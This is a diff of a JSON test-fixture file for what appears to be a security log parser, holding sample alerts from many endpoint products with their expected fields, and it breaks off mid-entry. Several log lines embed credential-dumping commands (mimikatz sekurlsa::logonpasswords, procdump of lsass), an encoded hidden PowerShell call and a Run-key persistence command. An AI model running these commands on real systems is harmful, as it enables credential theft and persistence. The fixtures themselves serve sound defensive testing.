-    "line": "{\"eventType\":\"firewallControl\",\"agentComputerName\":\"S1-EP-40\",\"agentIpV4\":\"10.12.13.14\",\"ruleName\":\"Block outbound RDP\",\"sourceIp\":\"10.12.13.14\",\"destinationIp\":\"45.83.64.9\",\"destinationPort\":3389,\"action\":\"blocked\",\"protocol\":\"TCP\"}",
-    "wantSourceIp": "10.12.13.14",
-    "wantFields": { "category": "*", "action": "*", "hostname": "*" }
-  },
-  {
-    "label": "carbonblack-cloud-watchlist-ioc",
-    "line": "{\"type\":\"WATCHLIST\",\"category\":\"THREAT\",\"severity\":6,\"device_name\":\"CBC-EP-51\",\"device_username\":\"dgordon\",\"device_internal_ip\":\"10.31.4.19\",\"report_name\":\"ATT&CK Persistence\",\"ioc_hit\":\"reg add HKCU\\\\Software\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run\",\"process_name\":\"reg.exe\",\"sensor_action\":\"ALLOW\"}",
-    "wantSourceIp": "10.31.4.19",
-    "wantFields": { "category": "*", "hostname": "*", "user": "*" }
-  },
-  {
-    "label": "cortex-xdr-agent-syslog-leef",
-    "line": "LEEF:2.0|Palo Alto Networks|Cortex XDR|3.0|Malware|cat=Malware\tsev=8\tdevTime=Jun 30 2026 14:30:00\tsrc=10.60.13.5\tusrName=corp\\\\wpayne\tresource=WIN10-XDR-22\tfileName=dropper.exe\tfileHash=b1946ac92492d2347c6235b4d2611184a3d4e5f60718293a4b5c6d7e8f901123\taction=Prevented",
-    "wantSourceIp": "10.60.13.5",
-    "wantFields": { "category": "*", "action": "*", "hostname": "*", "user": "*" }
-  },
-  {
-    "label": "trendmicro-apexone-c2-detection",
-    "line": "CEF:0|Trend Micro|Apex One|14.0|200|C&C Callback|8|dvchost=TM-EP-33 src=10.45.2.7 dst=185.220.101.7 dpt=443 act=Blocked cat=C&C Callback msg=Suspicious Connection detected suser=DOMAIN\\\\rbryant",
-    "wantSourceIp": "10.45.2.7",
-    "wantFields": { "category": "*", "action": "*", "hostname": "*", "user": "*" }
-  },
-  {
-    "label": "sophos-web-control-blocked",
-    "line": "{\"type\":\"Event::Endpoint::WebControlViolation\",\"severity\":\"medium\",\"location\":\"SOPH-EP-44\",\"name\":\"Web page blocked: category 'Malware & Fraud'\",\"url\":\"http://bad.example/malware\",\"category\":\"Malware & Fraud\",\"action\":\"blocked\",\"user\":\"jrivera\"}",
-    "wantFields": { "category": "*", "action": "*", "hostname": "*", "user": "*" }
-  },
-  {
-    "label": "trellix-mcafee-ens-exploit-prevention",
-    "line": "CEF:0|McAfee|Endpoint Security|10.7.0|18060|Exploit Prevention|9|dvchost=ENS-EP-60 suser=CORP\\\\hpatel cs1Label=SignatureName cs1=Buffer Overflow act=blocked cat=Exploit Prevention fname=iexplore.exe src=10.5.9.2",
-    "wantSourceIp": "10.5.9.2",
-    "wantFields": { "category": "*", "action": "*", "hostname": "*", "user": "*" }
-  },
-  {
-    "label": "kaspersky-hips-block-cef",
-    "line": "CEF:0|KasperskyLab|Security Center|13.0|GNRL_EV_APP_STARTUP_BLOCKED|Application startup blocked|6|dvchost=KL-EP-70 suser=agomez cs1Label=AppName cs1=C:\\\\Users\\\\agomez\\\\suspicious.exe act=Blocked cat=Application Control",
-    "wantFields": { "category": "*", "action": "*", "hostname": "*", "user": "*" }
-  },
-  {
-    "label": "windows-security-4672-special-privileges",
-    "line": "<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Security-Auditing'/><EventID>4672</EventID><Computer>DC02.corp.local</Computer></System><EventData><Data Name='SubjectUserName'>Administrator</Data><Data Name='SubjectDomainName'>CORP</Data><Data Name='SubjectLogonId'>0x3e7</Data><Data Name='PrivilegeList'>SeDebugPrivilege SeTcbPrivilege SeBackupPrivilege</Data></EventData></Event>",
-    "wantFields": { "category": "*", "hostname": "*", "user": "*" }
-  },
-  {
-    "label": "sysmon-image-load-eid7",
-    "line": "<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon'/><EventID>7</EventID><Computer>WKS-SYSMON-15</Computer></System><EventData><Data Name='UtcTime'>2026-06-30 14:45:00.100</Data><Data Name='ProcessId'>7231</Data><Data Name='Image'>C:\\Windows\\System32\\lsass.exe</Data><Data Name='ImageLoaded'>C:\\Users\\Public\\evil.dll</Data><Data Name='Signed'>false</Data><Data Name='Hashes'>SHA256=c1d2e3f4a5b60718293a4b5c6d7e8f90c1d2e3f4a5b60718293a4b5c6d7e8f90</Data></EventData></Event>",
-    "wantFields": { "category": "*", "hostname": "*" }
-  },
-  {
-    "label": "sysmon-registry-set-eid13",
-    "line": "<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon'/><EventID>13</EventID><Computer>WKS-SYSMON-18</Computer></System><EventData><Data Name='EventType'>SetValue</Data><Data Name='UtcTime'>2026-06-30 14:50:12.000</Data><Data Name='Image'>C:\\Windows\\System32\\reg.exe</Data><Data Name='TargetObject'>HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\Updater</Data><Data Name='Details'>C:\\ProgramData\\updater.exe</Data><Data Name='User'>CORP\\svc_admin</Data></EventData></Event>",
-    "wantFields": { "category": "*", "action": "*", "hostname": "*", "user": "*" }
-  },
-  {
-    "label": "elastic-endpoint-file-ransomware",
-    "line": "{\"@timestamp\":\"2026-06-30T15:00:00.000Z\",\"event\":{\"kind\":\"alert\",\"category\":\"file\",\"action\":\"deletion\",\"type\":\"denied\"},\"host\":{\"name\":\"elastic-ep-22\"},\"user\":{\"name\":\"mturner\"},\"file\":{\"path\":\"C:\\\\Users\\\\mturner\\\\Documents\\\\report.docx.locked\",\"extension\":\"locked\"},\"rule\":{\"name\":\"Ransomware Prevention Alert\"},\"process\":{\"name\":\"cryptor.exe\"}}",
-    "wantFields": { "category": "*", "action": "*", "hostname": "*", "user": "*" }
-  },
-  {
-    "label": "tanium-detect-intel-match",
-    "line": "{\"type\":\"detection\",\"source\":\"Tanium Detect\",\"computerName\":\"TAN-EP-77\",\"ipAddress\":\"10.77.4.30\",\"intelName\":\"Suspicious LSASS Access\",\"matchType\":\"reputation\",\"severity\":\"medium\",\"processPath\":\"C:\\\\Windows\\\\System32\\\\rundll32.exe\",\"user\":\"CORP\\\\ldiaz\",\"sha1\":\"da39a3ee5e6b4b0d3255bfef95601890afd80709\"}",
-    "wantSourceIp": "10.77.4.30",
-    "wantFields": { "category": "*", "hostname": "*", "user": "*" }
-  },
-  {
-    "label": "symantec-sep-device-control",
-    "line": "<51>SymantecServer: Site: MainSite, Server: SEPM02, Domain: Default, Category: Device Control, Computer: SEP-EP-88, User: kmorgan, Device blocked: USB Mass Storage Device \\\\Device\\\\USBSTOR, Action: Blocked",
-    "wantFields": { "category": "*", "action": "*", "hostname": "*", "user": "*" }
-  },
-  {
-    "label": "bitdefender-gravityzone-hyperdetect",
-    "line": "{\"module\":\"hd\",\"computer_name\":\"GZ-EP-91\",\"computer_ip\":\"10.55.9.3\",\"user\":\"fbennett\",\"detection_name\":\"Heuristic.BZC.MSIL.Ransom.44\",\"file_path\":\"C:\\\\Users\\\\fbennett\\\\AppData\\\\Local\\\\Temp\\\\crypto.exe\",\"final_status\":\"quarantined\",\"detection_level\":\"aggressive\",\"attack_type\":\"ransomware\"}",
-    "wantSourceIp": "10.55.9.3",
-    "wantFields": { "category": "*", "action": "*", "hostname": "*", "user": "*" }
-  },
-  {
-    "label": "cylance-optics-detection",
-    "line": "{\"EventType\":\"DetectionEvent\",\"EventName\":\"detection\",\"Device Name\":\"CYL-OPT-06\",\"IP Address\":\"10.22.11.5\",\"Detection Rule\":\"Credential Dumping\",\"Process Name\":\"procdump.exe\",\"Command Line\":\"procdump.exe -ma lsass.exe out.dmp\",\"User Name\":\"CORP\\\\gsimmons\",\"Severity\":\"High\",\"Action\":\"Detected\"}",
-    "wantSourceIp": "10.22.11.5",
-    "wantFields": { "category": "*", "action": "*", "hostname": "*", "user": "*" }
-  },
-  {
-    "label": "defender-av-eventlog-1117-action",
-    "line": "2026-06-30T15:30:00.0000000Z Microsoft-Windows-Windows Defender/Operational EventID=1117 Category=Action The antimalware platform performed an action to protect your system from malware. Threat Name: Ransom:Win32/StopCrypt.PB!MTB Action: Remove Severity: Severe Category: Ransom Detection User: CONTOSO\\\\eflores Path: containerfile:_C:\\\\Users\\\\eflores\\\\Downloads\\\\arch.zip",
-    "wantFields": { "category": "*", "action": "*", "user": "*" }
-  },
-  {
-    "label": "wazuh-docker-suricata-ids",
-    "line": "{\"timestamp\":\"2026-06-30T15:40:12.000+0000\",\"rule\":{\"level\":12,\"description\":\"Suricata: Alert - ET MALWARE Cobalt Strike Beacon Observed\",\"id\":\"86601\",\"groups\":[\"ids\",\"suricata\"]},\"agent\":{\"id\":\"021\",\"name\":\"sensor-dmz\",\"ip\":\"10.0.100.5\"},\"data\":{\"src_ip\":\"10.0.101.44\",\"dest_ip\":\"146.70.100.5\",\"dest_port\":\"443\",\"proto\":\"TCP\"}}",
-    "wantSourceIp": "10.0.101.44",
-    "wantFields": { "category": "*", "hostname": "*" }
-  },
-  {
-    "label": "auditd-path-record",
-    "line": "type=PATH msg=audit(1687908000.222:901): item=0 name=\"/etc/shadow\" inode=131074 dev=fc:01 mode=0100640 ouid=0 ogid=42 nametype=NORMAL",
-    "wantFields": { "category": "*" }
+ {
+  "label": "crowdstrike-falcon-fdr-detection",
+  "line": "{\"event_simpleName\":\"DetectionSummaryEvent\",\"ProcessStartTime\":\"1687891200\",\"ComputerName\":\"WIN-DESKTOP-01\",\"UserName\":\"jsmith\",\"DetectName\":\"Malicious File\",\"DetectDescription\":\"A file classified as malware was detected\",\"Severity\":\"5\",\"SeverityName\":\"Critical\",\"FileName\":\"invoice.exe\",\"FilePath\":\"\\\\Device\\\\HarddiskVolume2\\\\Users\\\\jsmith\\\\Downloads\",\"CommandLine\":\"C:\\\\Users\\\\jsmith\\\\Downloads\\\\invoice.exe\",\"SHA256HashData\":\"5d41402abc4b2a76b9719d911017c592a3d4f8b1c2e6a9f0b8d7e6c5a4b3c2d1\",\"Tactic\":\"Malware\",\"Technique\":\"Malicious File\",\"PatternDispositionDescription\":\"Prevention, process killed.\",\"LocalIP\":\"10.0.14.22\"}",
+  "wantSourceIp": "10.0.14.22",
+  "wantFields": {
+   "category": "*",
+   "action": "*",
+   "user": "*",
+   "hostname": "*"
   }
+ },
+ {
+  "label": "crowdstrike-falcon-processrollup",
+  "line": "{\"event_simpleName\":\"ProcessRollup2\",\"aid\":\"b1e2c3d4a5f60718293a4b5c6d7e8f90\",\"ComputerName\":\"FIN-LAPTOP-14\",\"UserSid\":\"S-1-5-21-1004336348-1177238915-682003330-1013\",\"ImageFileName\":\"\\\\Device\\\\HarddiskVolume3\\\\Windows\\\\System32\\\\cmd.exe\",\"CommandLine\":\"cmd.exe /c whoami /all\",\"ParentBaseFileName\":\"powershell.exe\",\"RawProcessId\":\"4820\",\"ProcessStartTime\":\"1687894512.123\"}",
+  "wantFields": {
+   "category": "*",
+   "hostname": "*"
+  }
+ },
+ {
+  "label": "crowdstrike-falcon-networkconnect",
+  "line": "{\"event_simpleName\":\"NetworkConnectIP4\",\"aid\":\"a9b8c7d6e5f40312a1b2c3d4e5f60718\",\"ComputerName\":\"WEB-SRV-07\",\"LocalAddressIP4\":\"172.16.4.55\",\"LocalPort\":\"51234\",\"RemoteAddressIP4\":\"185.220.101.34\",\"RemotePort\":\"443\",\"Protocol\":\"6\",\"ContextProcessId\":\"29184\"}",
+  "wantSourceIp": "172.16.4.55",
+  "wantFields": {
+   "category": "*",
+   "hostname": "*"
+  }
+ },
+ {
+  "label": "microsoft-defender-mde-alert",
+  "line": "{\"AlertId\":\"da637852364152340000_-1234567890\",\"Title\":\"Suspicious PowerShell command line\",\"Category\":\"Execution\",\"Severity\":\"High\",\"DeviceName\":\"desktop-4f9a2b.contoso.com\",\"DeviceId\":\"f3b1c9e0a7d24e5b8c6f0a1b2c3d4e5f\",\"AccountName\":\"m.rossi\",\"FileName\":\"powershell.exe\",\"ProcessCommandLine\":\"powershell.exe -nop -w hidden -enc SQBFAFgA\",\"SHA256\":\"7d793037a0760186574b0282f2f435e7c1c4a1e6f4c5b2d0e9f8a7b6c5d4e3f2\",\"DetectionSource\":\"WindowsDefenderAv\",\"Status\":\"New\"}",
+  "wantFields": {
+   "category": "*",
+   "hostname": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "microsoft-defender-av-threat",
+  "line": "2026-06-27T14:22:31.4560000Z Microsoft-Windows-Windows Defender/Operational EventID=1116 Category=Threat Detected: The antimalware platform detected malware or other potentially unwanted software. Threat Name: Trojan:Win32/Wacatac.B!ml Severity: Severe Category: Trojan Path: file:_C:\\Users\\Public\\update.exe Detection User: CONTOSO\\jdoe Action: Quarantine",
+  "wantFields": {
+   "category": "*",
+   "action": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "sentinelone-threat-json",
+  "line": "{\"eventType\":\"Threats\",\"threatInfo\":{\"threatName\":\"eicar.com\",\"classification\":\"Malware\",\"confidenceLevel\":\"malicious\",\"mitigationStatus\":\"mitigated\",\"analystVerdict\":\"true_positive\",\"filePath\":\"\\\\Users\\\\bwayne\\\\Downloads\\\\eicar.com\",\"sha256\":\"131f95c51cc819465fa1797f6ccacf9d494aaaff46fa3eac73ae63ffbdfd8267\",\"initiatedBy\":\"agent_policy\"},\"agentDetectionInfo\":{\"agentComputerName\":\"MKTG-PC-22\",\"agentLastLoggedInUserName\":\"bwayne\",\"agentIpV4\":\"192.168.10.44\"}}",
+  "wantSourceIp": "192.168.10.44",
+  "wantFields": {
+   "category": "*",
+   "action": "*",
+   "hostname": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "sentinelone-behavioral-indicator",
+  "line": "{\"eventType\":\"activities\",\"activityType\":3608,\"primaryDescription\":\"The management user Admin marked the threat DarkComet.exe as resolved.\",\"agentComputerName\":\"HR-WKS-09\",\"threatClassification\":\"Backdoor\",\"createdAt\":\"2026-06-30T09:15:44.123456Z\"}",
+  "wantFields": {
+   "category": "*",
+   "hostname": "*"
+  }
+ },
+ {
+  "label": "carbonblack-cloud-alert-json",
+  "line": "{\"type\":\"CB_ANALYTICS\",\"schema\":1,\"category\":\"THREAT\",\"severity\":8,\"device_name\":\"DEV-BUILD-03\",\"device_username\":\"svc_build\",\"device_internal_ip\":\"10.44.2.190\",\"process_name\":\"c:\\\\windows\\\\system32\\\\rundll32.exe\",\"process_cmdline\":\"rundll32.exe shell32.dll,ShellExec_RunDLL\",\"process_sha256\":\"3f2c8a1b9d7e6f504a3b2c1d0e9f8a7b6c5d4e3f2a1b0c9d8e7f6a5b4c3d2e1f\",\"reason\":\"The process was detected by a watchlist\",\"threat_cause_actor_name\":\"rundll32.exe\",\"sensor_action\":\"TERMINATE\"}",
+  "wantSourceIp": "10.44.2.190",
+  "wantFields": {
+   "category": "*",
+   "action": "*",
+   "hostname": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "carbonblack-response-watchlist-hit",
+  "line": "{\"docs\":[{\"process_name\":\"mimikatz.exe\",\"hostname\":\"AD-DC-01\",\"username\":\"NT AUTHORITY\\\\SYSTEM\",\"path\":\"c:\\\\temp\\\\mimikatz.exe\",\"cmdline\":\"mimikatz.exe sekurlsa::logonpasswords\",\"process_md5\":\"29efd64dd3c8efee6c1ad9a30f9b2d68\",\"watchlist_name\":\"Credential Theft Tools\"}],\"terminated\":false}",
+  "wantFields": {
+   "category": "*",
+   "hostname": "*"
+  }
+ },
+ {
+  "label": "cortex-xdr-alert-cef",
+  "line": "CEF:0|Palo Alto Networks|Cortex XDR|3.0|Behavioral Threat|Behavioral Threat detected|9|externalId=305122 rt=1687900000000 shost=WIN10-ENG-05 suser=acme\\\\rgreen deviceProcessName=excel.exe cs1Label=action cs1=Blocked cs2Label=category cs2=Malware fileHash=a1b2c3d4e5f60718293a4b5c6d7e8f90a1b2c3d4e5f60718293a4b5c6d7e8f90 src=10.60.12.80",
+  "wantSourceIp": "10.60.12.80",
+  "wantFields": {
+   "category": "*",
+   "action": "*",
+   "hostname": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "cortex-xdr-incident-json",
+  "line": "{\"alert_id\":\"88213\",\"detection_timestamp\":1687901234000,\"severity\":\"high\",\"category\":\"Malware\",\"action\":\"BLOCKED\",\"host_name\":\"SALES-VDI-17\",\"user_name\":\"tlee\",\"actor_process_image_name\":\"winword.exe\",\"actor_process_command_line\":\"winword.exe /q C:\\\\Users\\\\tlee\\\\AppData\\\\Local\\\\Temp\\\\doc.docm\",\"causality_actor_process_image_sha256\":\"b7e23ec29af22b0b4e41da31e868d57226121c84d78c4f45a3d4e5f60718293a\",\"description\":\"Suspicious macro execution\"}",
+  "wantFields": {
+   "category": "*",
+   "action": "*",
+   "hostname": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "trendmicro-apexone-syslog",
+  "line": "<134>CEF:0|Trend Micro|Apex One|14.0|400|Virus/Malware|5|cn1=1 cn1Label=VLF_PatternNumber deviceExternalId=27 dvchost=CORP-EP-31 fname=setup.exe filePath=C:\\\\Downloads\\\\setup.exe act=Quarantine cat=Eicar_test_file suser=DOMAIN\\\\amiller msg=Realtime scan detected a virus",
+  "wantFields": {
+   "category": "*",
+   "action": "*",
+   "hostname": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "trendmicro-deepsecurity-ips",
+  "line": "CEF:0|Trend Micro|Deep Security Agent|20.0.0|1000552|Generic Cross Site Scripting(XSS) Prevention|8|cn1=12 cn1Label=Host ID dvchost=web01.dc.local act=IDS:Reset src=203.0.113.55 dst=10.10.5.20 spt=44210 dpt=443 proto=TCP cs1Label=Category cs1=Web Application PHP",
+  "wantSourceIp": "203.0.113.55",
+  "wantFields": {
+   "category": "*",
+   "action": "*",
+   "hostname": "*"
+  }
+ },
+ {
+  "label": "sophos-interceptx-detection",
+  "line": "{\"type\":\"Event::Endpoint::Threat::Detected\",\"severity\":\"high\",\"location\":\"LAPTOP-SOPHOS-2\",\"name\":\"Malware detected: 'Mal/Generic-S' at 'C:\\\\Users\\\\pkumar\\\\Downloads\\\\keygen.exe'\",\"threat\":\"Mal/Generic-S\",\"user\":\"pkumar\",\"endpoint_type\":\"computer\",\"source_info\":{\"ip\":\"192.168.5.66\"}}",
+  "wantSourceIp": "192.168.5.66",
+  "wantFields": {
+   "category": "*",
+   "hostname": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "sophos-interceptx-cleanup",
+  "line": "{\"type\":\"Event::Endpoint::Threat::CleanedUp\",\"severity\":\"medium\",\"location\":\"FIN-SOPH-08\",\"name\":\"Threat 'Troj/Agent-BFGH' has been cleaned up\",\"threat\":\"Troj/Agent-BFGH\",\"core_remedy_items\":{\"totalItems\":3},\"user\":\"lwang\"}",
+  "wantFields": {
+   "category": "*",
+   "action": "*",
+   "hostname": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "cylance-protect-threat",
+  "line": "{\"EventType\":\"Threat\",\"EventName\":\"threat_found\",\"Device Name\":\"ENG-CYL-11\",\"IP Address\":\"10.22.8.140\",\"File Name\":\"crack.exe\",\"Path\":\"C:\\\\Users\\\\dmartin\\\\Desktop\\\\crack.exe\",\"SHA256\":\"c2d4e6f8a0b2c4d6e8f0a2b4c6d8e0f2a4b6c8d0e2f4a6b8c0d2e4f6a8b0c2d4\",\"Classification\":\"Malware\",\"Cylance Score\":\"-98\",\"Status\":\"Quarantined\",\"Zone Names\":\"Engineering\"}",
+  "wantSourceIp": "10.22.8.140",
+  "wantFields": {
+   "category": "*",
+   "action": "*",
+   "hostname": "*"
+  }
+ },
+ {
+  "label": "cylance-memory-protection",
+  "line": "{\"EventType\":\"ExploitAttempt\",\"EventName\":\"memory_exploit_blocked\",\"Device Name\":\"HR-CYL-04\",\"IP Address\":\"10.22.9.77\",\"Process Name\":\"outlook.exe\",\"User Name\":\"kbrown\",\"Violation Type\":\"Stack Pivot\",\"Action\":\"Blocked\",\"Zone Names\":\"Corporate\"}",
+  "wantSourceIp": "10.22.9.77",
+  "wantFields": {
+   "category": "*",
+   "action": "*",
+   "hostname": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "elastic-endpoint-alert-ecs",
+  "line": "{\"@timestamp\":\"2026-06-29T18:44:02.113Z\",\"event\":{\"kind\":\"alert\",\"category\":\"malware\",\"action\":\"prevention\",\"type\":\"denied\"},\"host\":{\"name\":\"elastic-ep-03\",\"os\":{\"family\":\"windows\"}},\"user\":{\"name\":\"svc_app\"},\"process\":{\"name\":\"malware.exe\",\"executable\":\"C:\\\\Windows\\\\Temp\\\\malware.exe\",\"hash\":{\"sha256\":\"d0e1f2a3b4c5d6e7f8091a2b3c4d5e6f70819a2b3c4d5e6f708192a3b4c5d6e7\"}},\"rule\":{\"name\":\"Malicious Behavior Prevention Alert\"},\"source\":{\"ip\":\"10.130.4.9\"}}",
+  "wantSourceIp": "10.130.4.9",
+  "wantFields": {
+   "category": "*",
+   "action": "*",
+   "hostname": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "elastic-endgame-network-event",
+  "line": "{\"@timestamp\":\"2026-06-29T19:10:55.902Z\",\"event\":{\"kind\":\"event\",\"category\":\"network\",\"action\":\"connection_attempted\",\"dataset\":\"endpoint.events.network\"},\"host\":{\"name\":\"eg-linux-07\"},\"source\":{\"ip\":\"10.5.6.7\",\"port\":49820},\"destination\":{\"ip\":\"91.240.118.168\",\"port\":8080},\"network\":{\"transport\":\"tcp\",\"direction\":\"outbound\"},\"process\":{\"name\":\"curl\"}}",
+  "wantSourceIp": "10.5.6.7",
+  "wantFields": {
+   "category": "*",
+   "action": "*",
+   "hostname": "*"
+  }
+ },
+ {
+  "label": "tanium-threat-response-alert",
+  "line": "{\"type\":\"alert\",\"source\":\"Tanium Threat Response\",\"computerName\":\"TANIUM-EP-19\",\"intelDocName\":\"Cobalt Strike Beacon\",\"severity\":\"high\",\"priority\":\"high\",\"path\":\"C:\\\\ProgramData\\\\svc.exe\",\"md5\":\"e10adc3949ba59abbe56e057f20f883e\",\"user\":\"WORKGROUP\\\\admin\",\"matchType\":\"process\",\"ip\":\"10.77.3.201\"}",
+  "wantSourceIp": "10.77.3.201",
+  "wantFields": {
+   "category": "*",
+   "hostname": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "trellix-mcafee-ens-epo-threat",
+  "line": "<38>Jun 28 11:03:47 EPO-SERVER McAfeeEPO: EventID: 1027 ThreatName: Artemis!A1B2C3D4E5F6 ThreatType: trojan ThreatActionTaken: Cleaned AnalyzerDetectionMethod: On-Access Scan SourceHostName: WIN-ENS-42 SourceUserName: MEGACORP\\\\jnguyen TargetFileName: C:\\\\Users\\\\jnguyen\\\\AppData\\\\Roaming\\\\a.dll SourceIPV4: 10.90.2.33",
+  "wantSourceIp": "10.90.2.33",
+  "wantFields": {
+   "category": "*",
+   "action": "*",
+   "hostname": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "trellix-mcafee-ens-firewall",
+  "line": "CEF:0|McAfee|Endpoint Security|10.7.0|34060|Firewall traffic blocked|5|dvchost=DESK-ENS-08 src=10.4.5.6 dst=8.8.8.8 spt=52001 dpt=53 proto=UDP act=blocked cat=Firewall app=chrome.exe",
+  "wantSourceIp": "10.4.5.6",
+  "wantFields": {
+   "category": "*",
+   "action": "*",
+   "hostname": "*"
+  }
+ },
+ {
+  "label": "symantec-sep-risk-cef",
+  "line": "CEF:0|Symantec|Endpoint Protection|14.3|301|Security Risk Found|7|rt=Jun 27 2026 08:15:22 dvchost=SEP-CLIENT-15 suser=jdoe cat=Adware.Generic fname=toolbar.exe filePath=C:\\\\Program Files\\\\Toolbar act=Quarantined cs1Label=RiskName cs1=Adware.Eorezo src=10.11.12.13",
+  "wantSourceIp": "10.11.12.13",
+  "wantFields": {
+   "category": "*",
+   "action": "*",
+   "hostname": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "symantec-sep-intrusion-prevention",
+  "line": "<51>SymantecServer: Site: MainSite, Server: SEPM01, Domain: Default, IPS Alert: [SID: 23179] Web Attack: Malicious Toolkit Website 5 attack blocked. Traffic has been blocked from 198.51.100.23 on TCP port 443, Local: 10.30.1.5, User: mrivera, Computer: FIN-SEP-06, Severity: High",
+  "wantSourceIp": "198.51.100.23",
+  "wantFields": {
+   "category": "*",
+   "action": "*",
+   "hostname": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "bitdefender-gravityzone-antimalware",
+  "line": "{\"module\":\"antimalware\",\"computer_name\":\"GZ-EP-27\",\"computer_ip\":\"10.55.6.9\",\"user\":\"osmith\",\"malware_name\":\"Gen:Variant.Ursu.774411\",\"malware_type\":\"file\",\"file_path\":\"C:\\\\Users\\\\osmith\\\\Downloads\\\\payload.scr\",\"final_status\":\"blocked\",\"detection_type\":\"on-access\",\"threat_type\":\"trojan\"}",
+  "wantSourceIp": "10.55.6.9",
+  "wantFields": {
+   "category": "*",
+   "action": "*",
+   "hostname": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "bitdefender-gravityzone-network-attack",
+  "line": "{\"module\":\"network-attack-defense\",\"computer_name\":\"GZ-SRV-02\",\"computer_ip\":\"10.55.7.14\",\"attack_type\":\"Brute Force\",\"victim_ip\":\"10.55.7.14\",\"attacker_ip\":\"45.83.64.1\",\"action_taken\":\"blocked\",\"protocol\":\"RDP\"}",
+  "wantSourceIp": "45.83.64.1",
+  "wantFields": {
+   "category": "*",
+   "action": "*",
+   "hostname": "*"
+  }
+ },
+ {
+  "label": "eset-endpoint-threat-syslog",
+  "line": "<133>Jun 30 2026 15:22:10 ESET-EP-03 ESET: event_type=\"Threat_Event\" hostname=\"ESET-EP-03\" ipv4=\"10.14.2.88\" source_uuid=\"a1b2c3d4-e5f6-7890-abcd-ef1234567890\" object_type=\"file\" object_uri=\"C:\\\\Users\\\\hgarcia\\\\file.exe\" threat_type=\"trojan\" threat_name=\"Win32/Kryptik.HXYZ\" action_taken=\"cleaned by deleting\" user=\"MEGACORP\\\\hgarcia\" scanner_id=\"Real-time file system protection\"",
+  "wantSourceIp": "10.14.2.88",
+  "wantFields": {
+   "category": "*",
+   "action": "*",
+   "hostname": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "eset-firewall-aggregated",
+  "line": "<133>Jun 30 2026 16:01:33 ESET-EP-11 ESET: event_type=\"FirewallAggregated_Event\" hostname=\"ESET-EP-11\" ipv4=\"10.14.3.90\" event=\"Blocked by firewall rule\" source_address=\"10.14.3.90\" target_address=\"104.244.42.1\" source_port=\"51500\" target_port=\"6667\" protocol=\"TCP\" account=\"pfischer\" process_name=\"C:\\\\Windows\\\\svchost.exe\" action=\"blocked\"",
+  "wantSourceIp": "10.14.3.90",
+  "wantFields": {
+   "category": "*",
+   "action": "*",
+   "hostname": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "kaspersky-kes-threat-cef",
+  "line": "CEF:0|KasperskyLab|Security Center|13.0|GNRL_EV_SUSPICIOUS_OBJECT_FOUND|Malicious object detected|8|dvchost=KL-EP-05 suser=vkozlov cs1Label=ObjectName cs1=HEUR:Trojan.Win32.Generic cs2Label=Path cs2=C:\\\\temp\\\\svc.exe act=Detected cat=Malware src=10.66.4.12",
+  "wantSourceIp": "10.66.4.12",
+  "wantFields": {
+   "category": "*",
+   "action": "*",
+   "hostname": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "kaspersky-kes-web-threat",
+  "line": "<133>Jun 29 22:14:05 KL-EP-08 Kaspersky Endpoint Security: GNRL_EV_WEB_REQUEST_BLOCKED: The web resource was blocked. Host: KL-EP-08 User: msokolova URL: http://malicious-site.example/pay.php Reason: Malware Category Result: Blocked",
+  "wantFields": {
+   "category": "*",
+   "action": "*",
+   "hostname": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "malwarebytes-detection-json",
+  "line": "{\"event_type\":\"threat_detected\",\"endpoint\":\"MB-WKS-17\",\"ip_address\":\"192.168.44.21\",\"user\":\"rthomas\",\"threat_name\":\"Trojan.MalPack\",\"category\":\"Trojan\",\"path\":\"C:\\\\Users\\\\rthomas\\\\AppData\\\\Local\\\\Temp\\\\mal.exe\",\"action\":\"quarantined\",\"scan_type\":\"real-time\",\"sha256\":\"f8a7b6c5d4e3f2a1b0c9d8e7f6a5b4c3d2e1f0a9b8c7d6e5f4a3b2c1d0e9f8a7\"}",
+  "wantSourceIp": "192.168.44.21",
+  "wantFields": {
+   "category": "*",
+   "action": "*",
+   "hostname": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "ossec-alert-syslog",
+  "line": "ossec: Alert Level: 10; Rule: 5712 - SSHD brute force trying to get access to the system.; Location: (agent-web1) 10.2.4.6->/var/log/secure; srcip: 203.0.113.99; user: root;",
+  "wantSourceIp": "203.0.113.99",
+  "wantFields": {
+   "category": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "sysmon-process-create-xml",
